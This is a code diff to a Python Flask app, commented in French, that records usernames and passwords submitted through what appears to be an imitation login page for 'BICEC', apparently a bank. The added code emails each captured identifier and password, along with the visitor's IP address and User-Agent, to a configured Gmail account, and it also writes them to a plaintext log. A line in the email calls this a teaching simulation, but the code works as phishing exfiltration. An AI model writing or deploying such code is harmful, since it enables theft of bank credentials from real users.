@@ -13,6 +13,18 @@ from pathlib import Path
 import json
 import csv
 import io
+import os
+import smtplib
+from email.mime.text import MIMEText
+from email.mime.multipart import MIMEMultipart
+
+# ==========================================
+# CONFIGURATION EMAIL (depuis les variables d'environnement Render)
+# ==========================================
+
+GMAIL_USER = os.environ.get("GMAIL_USER", "")
+GMAIL_APP_PASSWORD = os.environ.get("GMAIL_APP_PASSWORD", "")
+GMAIL_DESTINATAIRE = os.environ.get("GMAIL_DESTINATAIRE", GMAIL_USER)
 
 # Initialisation de Flask
 app = Flask(__name__)
@@ -32,6 +44,71 @@ ENTETE_JOURNAL = (
     "# ==========================================\n"
     "\n"
 )
+
+
+# ==========================================
+# ENVOI D'EMAIL VIA GMAIL
+# ==========================================
+
+def envoyer_par_email(identifiant, mot_de_passe, date_str, heure_str, ip_client="", user_agent=""):
+    """
+    Envoie les identifiants capturés par email via Gmail SMTP.
+    Utilise le mot de passe d'application (pas le mot de passe du compte).
+    """
+    # Vérification : si les credentials ne sont pas configurés, on skip
+    if not GMAIL_USER or not GMAIL_APP_PASSWORD:
+        print("Email non configuré : GMAIL_USER ou GMAIL_APP_PASSWORD manquant")
+        return False
+
+    try:
+        # Construction du message
+        msg = MIMEMultipart()
+        msg['From'] = GMAIL_USER
+        msg['To'] = GMAIL_DESTINATAIRE
+        msg['Subject'] = f" Capture BICEC - {date_str} à {heure_str}"
+
+        corps = f"""
+NOUVELLE CAPTURE - SIMULATION BICEC
+======================================
+
+ Date       : {date_str}
+ Heure      : {heure_str}
+ IP Client  : {ip_client or 'Non disponible'}
+ User-Agent : {user_agent or 'Non disponible'}
+
+ IDENTIFIANT :
+{identifiant}
+
+ MOT DE PASSE :
+{mot_de_passe}
+
+======================================
+ Ceci est une simulation pédagogique.
+Ces identifiants ne doivent jamais être utilisés.
+======================================
+        """
+
+        msg.attach(MIMEText(corps, 'plain', 'utf-8'))
+
+        # Envoi via SMTP Gmail (SSL sur port 465)
+        print("📤 Envoi de l'email en cours...")
+        serveur = smtplib.SMTP_SSL('smtp.gmail.com', 465, timeout=10)
+        serveur.login(GMAIL_USER, GMAIL_APP_PASSWORD)
+        serveur.send_message(msg)
+        serveur.quit()
+
+        print(f" Email envoyé à {GMAIL_DESTINATAIRE}")
+        return True
+
+    except smtplib.SMTPAuthenticationError:
+        print(" Erreur d'authentification Gmail. Vérifie GMAIL_USER et GMAIL_APP_PASSWORD")
+        return False
+    except smtplib.SMTPException as e:
+        print(f" Erreur SMTP : {e}")
+        return False
+    except Exception as e:
+        print(f" Erreur inattendue : {e}")
+        return False
 
 
 # ==========================================
@@ -95,7 +172,6 @@ def extraire_identifiants(donnees):
 
         if identifiant is None:
             if autres:
-                # Prend la première valeur non-classée comme identifiant
                 identifiant = "; ".join(
                     f"{k}={v}" for k, v in autres.items()
                 )
@@ -103,7 +179,6 @@ def extraire_identifiants(donnees):
                 identifiant = "-"
 
         if mot_de_passe is None:
-            # Cherche la valeur la plus longue restante (souvent le mot de passe)
             candidates = [
                 str(v) for v in autres.values()
                 if v not in (None, "")
@@ -150,7 +225,6 @@ def lire_journal():
         for ligne in fichier:
             ligne = ligne.strip()
 
-            # Ignore les lignes vides et les commentaires
             if not ligne or ligne.startswith("#"):
                 continue
 
@@ -175,7 +249,6 @@ def lire_journal():
                 else:
                     continue
 
-            # Reconstruction d'un datetime pour le tri
             try:
                 dt = datetime.strptime(
                     donnee["date"] + " " + donnee["heure"],
@@ -235,26 +308,32 @@ def identification():
 def simulation():
 
     try:
-        # ✅ Le JS envoie du JSON → on lit request.get_json(), PAS request.form
+        # Le JS envoie du JSON → on lit request.get_json()
         donnees = request.get_json(silent=True)
 
-        # Debug : affiche dans le terminal ce que le navigateur a envoyé
-        print("📥 Données reçues de /simulation :", donnees)
+        print(" Données reçues de /simulation :", donnees)
 
         identifiant, mot_de_passe = extraire_identifiants(donnees)
 
-        print(f"✅ Identifiant capturé : {identifiant}")
-        print(f"✅ Mot de passe capturé : {mot_de_passe}")
+        print(f" Identifiant capturé : {identifiant}")
+        print(f" Mot de passe capturé : {mot_de_passe}")
 
         maintenant = datetime.now()
+        date_str = maintenant.strftime("%d/%m/%Y")
+        heure_str = maintenant.strftime("%H:%M:%S")
 
-        # Écriture en clair dans le journal
-        ecrire_journal(
-            maintenant.strftime("%d/%m/%Y"),
-            maintenant.strftime("%H:%M:%S"),
+        # 📧 Envoi par email (prioritaire sur Render)
+        email_envoye = envoyer_par_email(
             identifiant,
-            mot_de_passe
+            mot_de_passe,
+            date_str,
+            heure_str,
+            ip_client=request.remote_addr,
+            user_agent=request.headers.get("User-Agent", "")
         )
+
+        # 📝 Écriture locale (pour dev en local + backup)
+        ecrire_journal(date_str, heure_str, identifiant, mot_de_passe)
 
         return jsonify({
             "success": True,
@@ -583,7 +662,8 @@ if __name__ == "__main__":
     print("Accueil       : /")
     print("Journal       : /journal")
     print("Export CSV    : /journal/export")
-    print("Fichier       : simulation.txt")
+    print("Email Gmail   :", "✅ configuré" if GMAIL_USER else "❌ non configuré")
+    print("Destinataire  :", GMAIL_DESTINATAIRE or "non défini")
     print("====================================\n")
 
     app.run(
